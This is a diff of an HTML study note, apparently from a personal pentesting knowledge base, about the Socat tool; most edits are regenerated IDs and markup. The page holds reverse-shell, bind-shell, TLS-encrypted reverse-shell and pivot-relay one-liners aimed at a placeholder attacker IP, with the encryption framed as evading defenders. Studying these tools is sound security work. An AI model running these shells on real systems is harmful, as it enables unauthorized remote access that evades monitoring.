@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:45 -->
+<!-- 2026-12-01 Tue 21:29 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Socat</title>
@@ -868,18 +868,18 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgb630db9">Core Functionality</a></li>
-<li><a href="#org2b49310">Running Socat</a>
+<li><a href="#orgffc6757">Core Functionality</a></li>
+<li><a href="#org9717dfe">Running Socat</a>
 <ul>
-<li><a href="#orgff72e28">Fully Interactive Reverse Shell (PTY)</a></li>
-<li><a href="#org9621e95">Bind Shell</a></li>
-<li><a href="#orga22fda2">File Transfer</a></li>
-<li><a href="#orgdc46394">Encrypted Shell (SSL/TLS)</a></li>
-<li><a href="#org47795e6">Port Forwarding / Relay</a></li>
+<li><a href="#orgb3940fd">Fully Interactive Reverse Shell (PTY)</a></li>
+<li><a href="#org95b1ead">Bind Shell</a></li>
+<li><a href="#org92eee10">File Transfer</a></li>
+<li><a href="#orgc7e0044">Encrypted Shell (SSL/TLS)</a></li>
+<li><a href="#orgc6a5fed">Port Forwarding / Relay</a></li>
 </ul>
 </li>
-<li><a href="#org9f83675">Advantages in Cybersecurity</a></li>
-<li><a href="#org587414a">Tips</a></li>
+<li><a href="#org99fc7cd">Advantages in Cybersecurity</a></li>
+<li><a href="#org95d30e8">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -899,9 +899,9 @@ Related: <a href="20260206T060717--netcat__cybersecurity_tool.html">Netcat</a>
          <a href="20260611T063239--port-forwarding__concept_cybersecurity_networking_pentesting.html">Port Forwarding</a>
          <a href="20260210T195356--secure-sockets-layer__concept_cybersecurity_networking.html">Secure Sockets Layer</a>
 </p>
-<div id="outline-container-orgb630db9" class="outline-2">
-<h2 id="orgb630db9">Core Functionality</h2>
-<div class="outline-text-2" id="text-orgb630db9">
+<div id="outline-container-orgffc6757" class="outline-2">
+<h2 id="orgffc6757">Core Functionality</h2>
+<div class="outline-text-2" id="text-orgffc6757">
 <p>
 Socat works by taking two addresses, defined by their address type
 and identifier, and connecting them. The format is always
@@ -959,13 +959,13 @@ and identifier, and connecting them. The format is always
 </table>
 </div>
 </div>
-<div id="outline-container-org2b49310" class="outline-2">
-<h2 id="org2b49310">Running Socat</h2>
-<div class="outline-text-2" id="text-org2b49310">
+<div id="outline-container-org9717dfe" class="outline-2">
+<h2 id="org9717dfe">Running Socat</h2>
+<div class="outline-text-2" id="text-org9717dfe">
 </div>
-<div id="outline-container-orgff72e28" class="outline-3">
-<h3 id="orgff72e28">Fully Interactive Reverse Shell (PTY)</h3>
-<div class="outline-text-3" id="text-orgff72e28">
+<div id="outline-container-orgb3940fd" class="outline-3">
+<h3 id="orgb3940fd">Fully Interactive Reverse Shell (PTY)</h3>
+<div class="outline-text-3" id="text-orgb3940fd">
 <p>
 The main reason to reach for Socat over Netcat — a genuinely usable
 shell with tab completion, <code>Ctrl+C</code>, and job control, rather than a
@@ -973,68 +973,68 @@ dumb pipe.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_64e4f9ce50e241bda63a777a8c1c4af6>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b24e8bea6f8e4a84850cfa9a89d5ab07>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_64e4f9ce50e241bda63a777a8c1c4af6=document.querySelector('button[name=btn_64e4f9ce50e241bda63a777a8c1c4af6]');
-copyBtnbtn_64e4f9ce50e241bda63a777a8c1c4af6.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Listener (attacker machine)\nsocat file:\`tty\`,raw,echo=0 tcp-listen:4444\n\n# Target — spawns a PTY-backed shell back to the listener\nsocat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:<attacker-ip>:4444\n`);copyBtnbtn_64e4f9ce50e241bda63a777a8c1c4af6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_64e4f9ce50e241bda63a777a8c1c4af6.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_b24e8bea6f8e4a84850cfa9a89d5ab07=document.querySelector('button[name=btn_b24e8bea6f8e4a84850cfa9a89d5ab07]');
+copyBtnbtn_b24e8bea6f8e4a84850cfa9a89d5ab07.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Listener (attacker machine)\nsocat file:\`tty\`,raw,echo=0 tcp-listen:4444\n\n# Target — spawns a PTY-backed shell back to the listener\nsocat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:<attacker-ip>:4444\n`);copyBtnbtn_b24e8bea6f8e4a84850cfa9a89d5ab07.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b24e8bea6f8e4a84850cfa9a89d5ab07.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Listener (attacker machine)
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Listener (attacker machine)
 </span>socat file:<span style="color: #feacd0;">`tty`</span>,raw,<span style="color: var(--clr-variable); background-color: var(--bg-variable);">echo</span>=0 tcp-listen:4444
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Target &#8212; spawns a PTY-backed shell back to the listener
 </span>socat exec:<span style="color: var(--clr-string); background-color: var(--bg-string);">'bash -li'</span>,pty,stderr,setsid,sigint,sane tcp:&lt;attacker-ip&gt;:4444
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org9621e95" class="outline-3">
-<h3 id="org9621e95">Bind Shell</h3>
-<div class="outline-text-3" id="text-org9621e95">
+<div id="outline-container-org95b1ead" class="outline-3">
+<h3 id="org95b1ead">Bind Shell</h3>
+<div class="outline-text-3" id="text-org95b1ead">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_9df0efce29bf494486125b911de10fd6>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a00ab47e5dff441b8f3660da90ce6f63>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_9df0efce29bf494486125b911de10fd6=document.querySelector('button[name=btn_9df0efce29bf494486125b911de10fd6]');
-copyBtnbtn_9df0efce29bf494486125b911de10fd6.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Target — listens and waits for the attacker to connect\nsocat tcp-listen:4444,reuseaddr,fork exec:'bash -li',pty,stderr,setsid,sigint,sane\n\n# Attacker connects to it\nsocat file:\`tty\`,raw,echo=0 tcp:<target-ip>:4444\n`);copyBtnbtn_9df0efce29bf494486125b911de10fd6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9df0efce29bf494486125b911de10fd6.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a00ab47e5dff441b8f3660da90ce6f63=document.querySelector('button[name=btn_a00ab47e5dff441b8f3660da90ce6f63]');
+copyBtnbtn_a00ab47e5dff441b8f3660da90ce6f63.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Target — listens and waits for the attacker to connect\nsocat tcp-listen:4444,reuseaddr,fork exec:'bash -li',pty,stderr,setsid,sigint,sane\n\n# Attacker connects to it\nsocat file:\`tty\`,raw,echo=0 tcp:<target-ip>:4444\n`);copyBtnbtn_a00ab47e5dff441b8f3660da90ce6f63.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a00ab47e5dff441b8f3660da90ce6f63.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Target &#8212; listens and waits for the attacker to connect
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Target &#8212; listens and waits for the attacker to connect
 </span>socat tcp-listen:4444,reuseaddr,fork exec:<span style="color: var(--clr-string); background-color: var(--bg-string);">'bash -li'</span>,pty,stderr,setsid,sigint,sane
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Attacker connects to it
 </span>socat file:<span style="color: #feacd0;">`tty`</span>,raw,<span style="color: var(--clr-variable); background-color: var(--bg-variable);">echo</span>=0 tcp:&lt;target-ip&gt;:4444
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orga22fda2" class="outline-3">
-<h3 id="orga22fda2">File Transfer</h3>
-<div class="outline-text-3" id="text-orga22fda2">
+<div id="outline-container-org92eee10" class="outline-3">
+<h3 id="org92eee10">File Transfer</h3>
+<div class="outline-text-3" id="text-org92eee10">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1e74d456e4494beb9e4c891ae3a45b18>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_09ccfab40883412a8c4ac93cda58392a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_1e74d456e4494beb9e4c891ae3a45b18=document.querySelector('button[name=btn_1e74d456e4494beb9e4c891ae3a45b18]');
-copyBtnbtn_1e74d456e4494beb9e4c891ae3a45b18.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Receiver\nsocat tcp-listen:4444,reuseaddr file:received_file,create\n\n# Sender\nsocat file:file_to_send tcp:<receiver-ip>:4444\n`);copyBtnbtn_1e74d456e4494beb9e4c891ae3a45b18.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1e74d456e4494beb9e4c891ae3a45b18.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_09ccfab40883412a8c4ac93cda58392a=document.querySelector('button[name=btn_09ccfab40883412a8c4ac93cda58392a]');
+copyBtnbtn_09ccfab40883412a8c4ac93cda58392a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Receiver\nsocat tcp-listen:4444,reuseaddr file:received_file,create\n\n# Sender\nsocat file:file_to_send tcp:<receiver-ip>:4444\n`);copyBtnbtn_09ccfab40883412a8c4ac93cda58392a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_09ccfab40883412a8c4ac93cda58392a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Receiver
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Receiver
 </span>socat tcp-listen:4444,reuseaddr file:received_file,create
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Sender
 </span>socat file:file_to_send tcp:&lt;receiver-ip&gt;:4444
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgdc46394" class="outline-3">
-<h3 id="orgdc46394">Encrypted Shell (SSL/TLS)</h3>
-<div class="outline-text-3" id="text-orgdc46394">
+<div id="outline-container-orgc7e0044" class="outline-3">
+<h3 id="orgc7e0044">Encrypted Shell (SSL/TLS)</h3>
+<div class="outline-text-3" id="text-orgc7e0044">
 <p>
 Wraps the connection in TLS — much harder for network defenders to
 inspect via plaintext signature matching than a standard reverse
@@ -1042,15 +1042,15 @@ shell.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_15ed0374373545f496811fc05dfa7df4>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_cb04a5001f2540cfa1e86ec59a1c58bf>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_15ed0374373545f496811fc05dfa7df4=document.querySelector('button[name=btn_15ed0374373545f496811fc05dfa7df4]');
-copyBtnbtn_15ed0374373545f496811fc05dfa7df4.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Generate a self-signed cert first\nopenssl req -newkey rsa:2048 -nodes -keyout server.pem -x509 -days 365 -out server.pem\n\n# Listener with SSL\nsocat openssl-listen:4444,cert=server.pem,verify=0 exec:'bash -li',pty,stderr,setsid,sigint,sane\n\n# Target connects over SSL\nsocat openssl:<attacker-ip>:4444,verify=0 exec:'bash -li',pty,stderr,setsid,sigint,sane\n`);copyBtnbtn_15ed0374373545f496811fc05dfa7df4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_15ed0374373545f496811fc05dfa7df4.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_cb04a5001f2540cfa1e86ec59a1c58bf=document.querySelector('button[name=btn_cb04a5001f2540cfa1e86ec59a1c58bf]');
+copyBtnbtn_cb04a5001f2540cfa1e86ec59a1c58bf.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Generate a self-signed cert first\nopenssl req -newkey rsa:2048 -nodes -keyout server.pem -x509 -days 365 -out server.pem\n\n# Listener with SSL\nsocat openssl-listen:4444,cert=server.pem,verify=0 exec:'bash -li',pty,stderr,setsid,sigint,sane\n\n# Target connects over SSL\nsocat openssl:<attacker-ip>:4444,verify=0 exec:'bash -li',pty,stderr,setsid,sigint,sane\n`);copyBtnbtn_cb04a5001f2540cfa1e86ec59a1c58bf.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cb04a5001f2540cfa1e86ec59a1c58bf.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Generate a self-signed cert first
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Generate a self-signed cert first
 </span>openssl req -newkey rsa:2048 -nodes -keyout server.pem -x509 -days 365 -out server.pem
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Listener with SSL
@@ -1058,13 +1058,13 @@ let res = copyTextToClipboard(`# Generate a self-signed cert first\nopenssl req 
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Target connects over SSL
 </span>socat openssl:&lt;attacker-ip&gt;:4444,<span style="color: var(--clr-variable); background-color: var(--bg-variable);">verify</span>=0 exec:<span style="color: var(--clr-string); background-color: var(--bg-string);">'bash -li'</span>,pty,stderr,setsid,sigint,sane
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org47795e6" class="outline-3">
-<h3 id="org47795e6">Port Forwarding / Relay</h3>
-<div class="outline-text-3" id="text-org47795e6">
+<div id="outline-container-orgc6a5fed" class="outline-3">
+<h3 id="orgc6a5fed">Port Forwarding / Relay</h3>
+<div class="outline-text-3" id="text-orgc6a5fed">
 <p>
 Standing socat up as a lightweight pivot between two networks —
 directly relevant when a compromised host has access to a segment
@@ -1072,25 +1072,25 @@ you don't.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_615bacfae0144669affa6dfc2b46d661>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1ecae6bb86c745ef9e9ba26741b7a704>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_615bacfae0144669affa6dfc2b46d661=document.querySelector('button[name=btn_615bacfae0144669affa6dfc2b46d661]');
-copyBtnbtn_615bacfae0144669affa6dfc2b46d661.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Relay all traffic from local port 8080 to a target only reachable\n# from the compromised host\nsocat tcp-listen:8080,reuseaddr,fork tcp:<internal-target-ip>:80\n`);copyBtnbtn_615bacfae0144669affa6dfc2b46d661.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_615bacfae0144669affa6dfc2b46d661.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_1ecae6bb86c745ef9e9ba26741b7a704=document.querySelector('button[name=btn_1ecae6bb86c745ef9e9ba26741b7a704]');
+copyBtnbtn_1ecae6bb86c745ef9e9ba26741b7a704.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Relay all traffic from local port 8080 to a target only reachable\n# from the compromised host\nsocat tcp-listen:8080,reuseaddr,fork tcp:<internal-target-ip>:80\n`);copyBtnbtn_1ecae6bb86c745ef9e9ba26741b7a704.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1ecae6bb86c745ef9e9ba26741b7a704.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Relay all traffic from local port 8080 to a target only reachable
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Relay all traffic from local port 8080 to a target only reachable
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">from the compromised host
 </span>socat tcp-listen:8080,reuseaddr,fork tcp:&lt;internal-target-ip&gt;:80
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org9f83675" class="outline-2">
-<h2 id="org9f83675">Advantages in Cybersecurity</h2>
-<div class="outline-text-2" id="text-org9f83675">
+<div id="outline-container-org99fc7cd" class="outline-2">
+<h2 id="org99fc7cd">Advantages in Cybersecurity</h2>
+<div class="outline-text-2" id="text-org99fc7cd">
 <ol class="org-ol">
 <li><b>Stable Shells:</b> Socat's ability to create a Pseudo-Terminal
 (PTY) session makes it superior to Netcat for creating reverse
@@ -1107,9 +1107,9 @@ networks, a critical technique in the
 </ol>
 </div>
 </div>
-<div id="outline-container-org587414a" class="outline-2">
-<h2 id="org587414a">Tips</h2>
-<div class="outline-text-2" id="text-org587414a">
+<div id="outline-container-org95d30e8" class="outline-2">
+<h2 id="org95d30e8">Tips</h2>
+<div class="outline-text-2" id="text-org95d30e8">
 <ul class="org-ul">
 <li>Socat's syntax is notoriously fiddly to remember exactly —
 keep the PTY reverse shell one-liner above bookmarked rather than
